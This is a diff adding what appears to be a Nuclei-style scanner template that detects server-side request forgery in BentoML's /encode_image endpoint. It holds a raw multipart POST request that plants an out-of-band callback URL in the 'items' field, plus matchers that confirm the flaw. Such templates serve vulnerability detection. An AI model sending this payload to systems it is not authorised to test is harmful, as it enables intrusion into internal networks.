@@ -1,0 +1,38 @@
+id: bentoml-ssrf
+info:
+  name: Bentoml - Server Side Request Forgery
+  severity: critical
+  tags:
+  - ssrf
+  - bentoml
+  - oast
+  - oob
+  - vuln
+requests:
+- raw:
+  - 'POST /encode_image HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryGqThdiCjrkRXHqIr
+
+
+    ------WebKitFormBoundaryGqThdiCjrkRXHqIr
+
+    Content-Disposition: form-data; name="items";
+
+
+    http://{{interactsh-url}}/{{rand}}
+
+    ------WebKitFormBoundaryGqThdiCjrkRXHqIr--
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+    - contains(interactsh_protocol,'http')
+    - contains(body, "error\":")
+    - status_code == 500
+    condition: and
